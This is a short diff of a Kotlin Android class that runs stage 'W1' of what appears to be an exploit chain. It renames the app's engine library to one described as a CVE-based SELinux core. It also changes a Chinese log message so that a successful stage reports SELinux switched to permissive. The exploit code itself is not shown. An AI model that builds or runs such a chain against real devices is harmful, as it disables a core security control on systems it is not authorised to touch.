@@ -8,7 +8,7 @@ import kotlinx.coroutines.withContext
 import java.io.File
 
 /**
- * W1, run from the **app's own engine**.
+ * W1, run from the **app's own engine** (`libghost98260.so`, the CVE-2026-98260 SELinux core).
  *
  * This is `w1.sh`'s logic (see `docs/analysis/current-chain-20260926.md` §1 and the script
  * itself, `/data/local/tmp/gl-w1/w1.sh`) with the app as the source of both the engine and
@@ -117,7 +117,7 @@ class W1Stage(private val context: Context) {
             }
             shown = emitNewLines(text, shown, onLog)
             if (text.contains(ChainSpec.W1_LANDED_MARKER)) {
-                onLog("[+] W1 落地：${ChainSpec.W1_LANDED_MARKER}（engine 保持 park，绝不清掉）")
+                onLog("[+] W1 落地：${ChainSpec.W1_LANDED_MARKER}（SELinux 已翻成 permissive；engine 退出）")
                 return true
             }
             val elapsed = System.currentTimeMillis() - started
@@ -162,7 +162,7 @@ class W1Stage(private val context: Context) {
 
     companion object {
         /** The app's own engine: the same binary the local (non-chain) run uses. */
-        const val LOCAL_ENGINE = "libghostlock.so"
+        const val LOCAL_ENGINE = "libghost98260.so"
 
         /** Local file the composed profile is written to before it is pushed. */
         const val LOCAL_PROFILE = "gl-profile.bin"
